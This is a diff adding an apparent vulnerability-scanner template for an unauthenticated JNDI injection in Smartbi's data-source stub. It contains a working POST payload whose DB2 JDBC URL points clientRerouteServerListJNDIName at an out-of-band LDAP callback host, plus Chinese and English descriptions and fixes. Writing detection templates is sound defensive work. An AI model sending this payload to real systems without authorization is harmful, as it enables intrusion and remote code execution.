@@ -1,0 +1,75 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv3-smartbi-db2-jndi
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /smartbi/vision/BusinessThemeServiceStub.js.stub
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: 'className=DataSourceService&methodName=testConnectionList&params=[[{"password":"123456789","maxConnection":100,"user":"test","driverType":"DB2_V9","validationQuery":"SELECT CURRENT DATE FROM SYSIBM.SYSDUMMY1","url":"jdbc:db2://127.0.0.1:50000/TESTDB:clientRerouteServerListJNDIName=ldap://$oobDomain/xxx;","name":"test2","driver":"com.ibm.db2.jcc.DB2Driver","id":"","desc":"","alias":"","dbCharset":"","identifierQuoteString":"\"","transactionIsolation":-1,"validationQueryMethod":0,"dbToCharset":"","authenticationType":"STATIC","driverCatalog":null,"extendProp":"{\"maxWaitConnectionTime\":-1,\"allowExcelImport\":false,\"applyToSmartbixDataset\":false,\"catalogType\":\"ProductBuiltIn\"}"}]]'
+    AdditionalParams: ''
+    Remark: 未认证调用数据源测试连接接口，DB2 JDBC url 中 clientRerouteServerListJNDIName 指向反连平台，触发 JNDI 外连
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: ''
+    OobWaitMs: 8000
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-74
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: [java]
+Tags: [jndi, rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Smartbi 数据源接口 DB2 clientRerouteServerListJNDIName JNDI 注入
+    Description: |
+      Smartbi 的 BusinessThemeServiceStub.js.stub 数据源测试连接接口可被未认证调用，
+      其 params 中 DB2 连接 url 的 clientRerouteServerListJNDIName 属性会被 DB2 JDBC
+      驱动当作 JNDI 地址加载，攻击者指向恶意 LDAP/RMI 服务即可实现 JNDI 注入，
+      结合反序列化利用链可导致远程代码执行。
+      判定依据（**OOB 反连**）：请求中嵌入反连平台唯一域名，仅当反连平台在等待窗口内
+      收到目标服务器发起的 LDAP 回连才判定命中，属带外带证据判定，误报率低；每个目标
+      的反连子域唯一，可排除第三方扫描器干扰。
+      已知边界：目标需出网可达反连平台；若目标网络禁止出站 DNS/LDAP 则无法命中，
+      建议对不出网目标结合延时/回显类方式人工复测。
+    Solution: |
+      升级 Smartbi 至官方修复版本；对数据源测试连接接口增加认证与访问控制；
+      过滤连接 url 中的 clientRerouteServerListJNDIName 等 JNDI 属性；
+      出口防火墙限制业务服务器对外 LDAP/RMI/DNS 外连。
+  en:
+    Name: Smartbi DataSource Stub DB2 clientRerouteServerListJNDIName JNDI Injection
+    Description: |
+      The data-source connection-testing stub /smartbi/vision/BusinessThemeServiceStub.js.stub
+      can be invoked unauthenticated. The clientRerouteServerListJNDIName property inside the
+      DB2 JDBC url of params is loaded by the DB2 driver as a JNDI address, so an attacker can
+      point it to a malicious LDAP/RMI server and achieve JNDI injection, leading to remote
+      code execution via deserialization gadgets.
+      Detection (OOB callback): the request embeds a unique out-of-band callback domain; a hit
+      requires the reverse platform to receive an LDAP callback from the target within the
+      wait window, which is evidence-backed and low false-positive; each target gets a unique
+      subdomain, ruling out third-party scanners.
+      Known limits: the target must be able to reach the reverse platform; if outbound
+      DNS/LDAP is blocked the check cannot trigger, retest manually with echo/delay methods.
+    Solution: |
+      Upgrade Smartbi to the fixed release; add authentication and access control to the
+      data-source test-connection endpoint; filter JNDI-related properties such as
+      clientRerouteServerListJNDIName from connection urls; restrict outbound LDAP/RMI/DNS
+      from business servers.
